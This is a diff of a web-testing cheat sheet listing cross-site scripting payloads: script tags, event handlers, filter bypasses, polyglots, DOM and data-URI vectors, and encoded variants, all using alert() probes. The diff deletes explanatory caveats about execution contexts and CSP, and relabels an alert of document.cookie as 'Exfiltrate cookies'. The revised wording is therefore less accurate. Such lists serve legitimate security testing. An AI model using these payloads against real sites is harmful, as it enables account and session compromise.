@@ -40,41 +40,63 @@ Cross-Site Scripting (XSS) allows injected HTML or JavaScript to execute in a vi
 
 <summary>Basic Payloads</summary>
 
-HTML examples need a sink that parses the supplied markup and permits the relevant script or event handler. Scripts inserted through `innerHTML` do not execute as ordinary parser-inserted scripts. `document.cookie` exposes only cookies accessible to JavaScript, not `HttpOnly` cookies. CSP can separately block execution.
-
 {% code title="Classic script injection" overflow="wrap" %}
-```html
+```text
 <script>alert(1)</script>
 ```
 {% endcode %}
 
 {% code title="Show current domain" overflow="wrap" %}
-```html
+```text
 <script>alert(document.domain)</script>
 ```
 {% endcode %}
 
-{% code title="Read accessible cookies" overflow="wrap" %}
-```html
+{% code title="Exfiltrate cookies" overflow="wrap" %}
+```text
 <script>alert(document.cookie)</script>
 ```
 {% endcode %}
 
 {% code title="Image error handler" overflow="wrap" %}
-```html
+```text
 <img src=x onerror=alert(1)>
 ```
 {% endcode %}
 
 {% code title="SVG load event" overflow="wrap" %}
-```html
+```text
 <svg onload=alert(1)>
 ```
 {% endcode %}
 
-{% code title="JavaScript URI scheme" overflow="wrap" %}
-```html
-javascript:alert(document.domain)
+{% code title="Body load event" overflow="wrap" %}
+```text
+<body onload=alert(1)>
+```
+{% endcode %}
+
+{% code title="Autofocus input" overflow="wrap" %}
+```text
+<input onfocus=alert(1) autofocus>
+```
+{% endcode %}
+
+{% code title="Marquee start event" overflow="wrap" %}
+```text
+<marquee onstart=alert(1)>
+```
+{% endcode %}
+
+{% code title="Details toggle event" overflow="wrap" %}
+```text
+<details open ontoggle=alert(1)>
+```
+{% endcode %}
+
+{% code title="Video error handler" overflow="wrap" %}
+```text
+<video src=x onerror=alert(1)>
 ```
 {% endcode %}
 
@@ -84,103 +106,63 @@ javascript:alert(document.domain)
 
 <summary>Event Handlers</summary>
 
-Load, focus, and toggle handlers depend on element insertion and browser behavior. Mouse and click handlers need the corresponding interaction; autofocus and the two-input blur pattern are not guaranteed to move focus in every page.
-
-{% code title="Body load event" overflow="wrap" %}
-```html
-<body onload=alert(1)>
-```
-{% endcode %}
-
-{% code title="Autofocus input" overflow="wrap" %}
-```html
-<input onfocus=alert(1) autofocus>
-```
-{% endcode %}
-
-{% code title="Marquee start event" overflow="wrap" %}
-```html
-<marquee onstart=alert(1)>
-```
-{% endcode %}
-
-{% code title="Details toggle event" overflow="wrap" %}
-```html
-<details open ontoggle=alert(1)>
-```
-{% endcode %}
-
-{% code title="Video error handler" overflow="wrap" %}
-```html
-<video src=x onerror=alert(1)>
-```
-{% endcode %}
-
 {% code title="Mouse over event" overflow="wrap" %}
-```html
+```text
 <div onmouseover="alert(1)">hover me</div>
 ```
 {% endcode %}
 
 {% code title="Mouse enter event" overflow="wrap" %}
-```html
+```text
 <div onmouseenter="alert(1)">hover me</div>
 ```
 {% endcode %}
 
 {% code title="Click handler" overflow="wrap" %}
-```html
+```text
 <a href="#" onclick="alert(1)">click</a>
 ```
 {% endcode %}
 
 {% code title="Blur with autofocus trick" overflow="wrap" %}
-```html
+```text
 <input onblur=alert(1) autofocus><input autofocus>
 ```
 {% endcode %}
 
 {% code title="Select focus event" overflow="wrap" %}
-```html
+```text
 <select onfocus=alert(1) autofocus>
 ```
 {% endcode %}
 
 {% code title="Textarea focus event" overflow="wrap" %}
-```html
+```text
 <textarea onfocus=alert(1) autofocus>
 ```
 {% endcode %}
 
-{% code title="Legacy keygen focus event" overflow="wrap" %}
-```html
+{% code title="Keygen focus event" overflow="wrap" %}
+```text
 <keygen onfocus=alert(1) autofocus>
 ```
 {% endcode %}
 
-`keygen` is obsolete and is retained only as a legacy-browser example; use supported focusable controls for current-browser checks.
-
 {% code title="Audio loadstart event" overflow="wrap" %}
-```html
+```text
 <audio src onloadstart=alert(1)>
 ```
 {% endcode %}
 
 {% code title="Form submit handler" overflow="wrap" %}
-```html
+```text
 <form onsubmit=alert(1)><input type=submit>
 ```
 {% endcode %}
 
-{% code title="Legacy object JavaScript URI probe" overflow="wrap" %}
-```html
+{% code title="Object with javascript URI" overflow="wrap" %}
+```text
 <object data="javascript:alert(1)">
-```
-{% endcode %}
-
-{% code title="Void href with mouse event" overflow="wrap" %}
-```html
-<a href="javascript:void(0)" onmouseover=alert(1)>x</a>
 ```
 {% endcode %}
 
@@ -188,73 +170,77 @@ Load, focus, and toggle handlers depend on element insertion and browser behavio
 
 <details open>
 
-<summary>Filter Bypasses & Context Escapes</summary>
+<summary>Filter Bypass</summary>
 
-These variants depend on the surrounding parser or sanitizer. The nested-tag string is not a working script tag by itself; it targets transformations that remove an inner tag and leave executable markup. Quote and closing-tag fragments must match the containing attribute or JavaScript string.
-
-{% code title="Mixed-case script tag" overflow="wrap" %}
-```html
+{% code title="Mixed case bypass" overflow="wrap" %}
+```text
 <ScRiPt>alert(1)</ScRiPt>
 ```
 {% endcode %}
 
 {% code title="Nested tag bypass" overflow="wrap" %}
-```html
+```text
 <scr<script>ipt>alert(1)</scr</script>ipt>
 ```
 {% endcode %}
 
 {% code title="Template literal instead of parentheses" overflow="wrap" %}
-```html
+```text
 <script>alert`1`</script>
 ```
 {% endcode %}
 
-{% code title="HTML entity encoding in handler" overflow="wrap" %}
-```html
+{% code title="HTML entity encoding" overflow="wrap" %}
+```text
 <img src=x onerror="&#97;&#108;&#101;&#114;&#116;(1)">
 ```
 {% endcode %}
 
-{% code title="Unicode escape in JavaScript" overflow="wrap" %}
-```html
+{% code title="Unicode escape in JS" overflow="wrap" %}
+```text
 <img src=x onerror=\u0061lert(1)>
 ```
 {% endcode %}
 
 {% code title="Slash instead of space" overflow="wrap" %}
-```html
+```text
 <img/src=x onerror=alert(1)>
 ```
 {% endcode %}
 
 {% code title="Comment to close tag" overflow="wrap" %}
-```html
+```text
 <img src=x onerror=alert(1)//>
 ```
 {% endcode %}
 
-{% code title="SVG without whitespace" overflow="wrap" %}
-```html
+{% code title="SVG no-space tag" overflow="wrap" %}
+```text
 <svg/onload=alert(1)>
 ```
 {% endcode %}
 
-{% code title="Break out of an attribute" overflow="wrap" %}
-```html
+{% code title="Break out of attribute" overflow="wrap" %}
+```text
 "><img src=x onerror=alert(1)>
 ```
 {% endcode %}
 
-{% code title="Break out of a JavaScript string" overflow="wrap" %}
-```javascript
+{% code title="Break out of JS string" overflow="wrap" %}
+```text
 '-alert(1)-'
 ```
 {% endcode %}
 
-{% code title="Close and reopen script block" overflow="wrap" %}
-```html
+{% code title="Close and reopen script" overflow="wrap" %}
+```text
 </script><script>alert(1)</script>
+```
+{% endcode %}
+
+{% code title="Void href with event" overflow="wrap" %}
+```text
+<a href="javascript:void(0)" onmouseover=alert(1)>x</a>
 ```
 {% endcode %}
 
@@ -264,28 +250,26 @@ These variants depend on the surrounding parser or sanitizer. The nested-tag str
 
 <summary>Polyglots</summary>
 
-Polyglots are context-dependent candidates, not universal bypasses. A sanitizer, CSP, or incompatible surrounding syntax can prevent execution.
-
 {% code title="Multi-context polyglot" overflow="wrap" %}
-```html
+```text
 jaVasCript:/*-/*`/*\`/*'/*"/**/(/* */oNcliCk=alert() )//%0D%0A%0d%0a//</stYle/</titLe/</teXtarEa/</scRipt/--!>\x3csVg/<sVg/oNloAd=alert()//>\x3e
 ```
 {% endcode %}
 
 {% code title="Gareth Heyes polyglot" overflow="wrap" %}
-```html
-';alert(String.fromCharCode(88,83,83))//';alert(String.fromCharCode(88,83,83))//";alert(String.fromCharCode(88,83,83))//";alert(String.fromCharCode(88,83,83))//--></SCRIPT>"><SCRIPT>alert(String.fromCharCode(88,83,83))</SCRIPT>
+```text
+';alert(String.fromCharCode(88,83,83))//';alert(String.fromCharCode(88,83,83))//";alert(String.fromCharCode(88,83,83))//";alert(String.fromCharCode(88,83,83))//--></SCRIPT>">'><SCRIPT>alert(String.fromCharCode(88,83,83))</SCRIPT>
 ```
 {% endcode %}
 
 {% code title="Short attribute escape polyglot" overflow="wrap" %}
-```html
+```text
 "><svg/onload=alert(1)>//
 ```
 {% endcode %}
 
 {% code title="Multi-context tag polyglot" overflow="wrap" %}
-```html
+```text
 javascript:/*--></title></style></textarea></script></xmp><svg/onload='+/"/+/onmouseover=1/+/[*/[]/+alert(1)//'>
 ```
 {% endcode %}
@@ -294,36 +278,40 @@ javascript:/*--></title></style></textarea></script></xmp><svg/onload='+/"/+/onm
 
 <details open>
 
-<summary>URL, DOM & Protocol Contexts</summary>
-
-A URL fragment or `window.name` value is a data source, not an execution sink. The page must read it, perform any needed decoding, and pass it to an unsafe HTML or JavaScript sink. A `data:` URL needs a context that permits navigation or embedding and can run in an isolated origin; it does not automatically inherit the application's origin.
+<summary>DOM-based XSS</summary>
 
 {% code title="Hash fragment injection" overflow="wrap" %}
-```html
+```text
 #<img src=x onerror=alert(1)>
 ```
 {% endcode %}
 
-{% code title="HTML data URI" overflow="wrap" %}
-```html
+{% code title="JavaScript URI scheme" overflow="wrap" %}
+```text
+javascript:alert(document.domain)
+```
+{% endcode %}
+
+{% code title="Data URI injection" overflow="wrap" %}
+```text
 data:text/html,<script>alert(1)</script>
 ```
 {% endcode %}
 
-{% code title="Base64 HTML data URI" overflow="wrap" %}
-```html
+{% code title="Base64 data URI" overflow="wrap" %}
+```text
 data:text/html;base64,PHNjcmlwdD5hbGVydCgxKTwvc2NyaXB0Pg==
 ```
 {% endcode %}
 
 {% code title="window.name injection" overflow="wrap" %}
-```javascript
+```text
 window.name='<script>alert(1)</script>'
 ```
 {% endcode %}
 
 {% code title="Location assignment" overflow="wrap" %}
-```javascript
+```text
 document.location="javascript:alert(1)"
 ```
 {% endcode %}
@@ -332,54 +320,52 @@ document.location="javascript:alert(1)"
 
 <details open>
 
-<summary>Encoding & Obfuscation</summary>
+<summary>Encoding Tricks</summary>
 
-Encoding is useful only when a later stage performs the matching decoding. HTML entities for angle brackets render as text rather than becoming script tags in that same HTML parse. Hexadecimal and Unicode escapes below are representations intended for a JavaScript string context; they are not standalone JavaScript programs.
-
-{% code title="URL-encoded script tag" overflow="wrap" %}
+{% code title="URL encoded" overflow="wrap" %}
 ```text
 %3Cscript%3Ealert(1)%3C/script%3E
 ```
 {% endcode %}
 
-{% code title="Double URL-encoded script tag" overflow="wrap" %}
+{% code title="Double URL encoded" overflow="wrap" %}
 ```text
 %253Cscript%253Ealert(1)%253C/script%253E
 ```
 {% endcode %}
 
-{% code title="Hexadecimal HTML entities" overflow="wrap" %}
-```html
+{% code title="Hex HTML entities" overflow="wrap" %}
+```text
 &#x3C;script&#x3E;alert(1)&#x3C;/script&#x3E;
 ```
 {% endcode %}
 
 {% code title="Decimal HTML entities" overflow="wrap" %}
-```html
+```text
 &#60;script&#62;alert(1)&#60;/script&#62;
 ```
 {% endcode %}
 
-{% code title="JavaScript hexadecimal escape" overflow="wrap" %}
+{% code title="JS hex escape" overflow="wrap" %}
 ```text
 \x3cscript\x3ealert(1)\x3c/script\x3e
 ```
 {% endcode %}
 
-{% code title="JavaScript Unicode escape" overflow="wrap" %}
+{% code title="JS unicode escape" overflow="wrap" %}
 ```text
 \u003cscript\u003ealert(1)\u003c/script\u003e
 ```
 {% endcode %}
 
-{% code title="Base64 decoded with eval" overflow="wrap" %}
-```html
+{% code title="Base64 eval" overflow="wrap" %}
+```text
 <script>eval(atob("YWxlcnQoMSk="))</script>
 ```
 {% endcode %}
 
-{% code title="String.fromCharCode with eval" overflow="wrap" %}
-```html
+{% code title="fromCharCode eval" overflow="wrap" %}
+```text
 <script>eval(String.fromCharCode(97,108,101,114,116,40,49,41))</script>
 ```
 {% endcode %}
